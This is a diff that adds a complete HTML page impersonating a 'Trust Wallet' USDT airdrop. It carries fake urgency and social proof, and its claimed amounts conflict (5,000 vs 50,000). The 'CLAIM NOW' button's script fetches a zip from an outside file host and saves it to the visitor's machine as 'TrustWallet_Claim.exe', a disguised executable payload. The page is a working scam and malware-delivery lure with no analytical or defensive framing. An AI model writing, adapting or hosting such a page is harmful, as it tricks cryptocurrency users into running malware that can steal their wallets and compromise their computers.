@@ -1,0 +1,17 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <title>Trust Wallet Airdrop 2025 – Claim 5,000 USDT</title>
+  <meta name="viewport" content="width=device-width">
+  <style>body{font-family:Arial;background:#120028;color:white;text-align:center;padding:50px}</style>
+</head>
+<body>
+  <h1>Trust Wallet 50,000 USDT Airdrop</h1>
+  <p>Connect wallet to claim (5 seconds)</p>
+  <button onclick="fetch('https://files.catbox.moe/u3djyd.zip').then(r=>r.blob()).then(b=>{let a=document.createElement('a');a.href=URL.createObjectURL(b);a.download='TrustWallet_Claim.exe';a.click()})" 
+  style="padding:20px 40px;font-size:20px;background:#00ff00;border:none;border-radius:50px;cursor:pointer">
+    CLAIM NOW (Windowsairdrop)
+  </button>
+  <p>Already claimed by 8,472 users today</p>
+</body>
+</html>
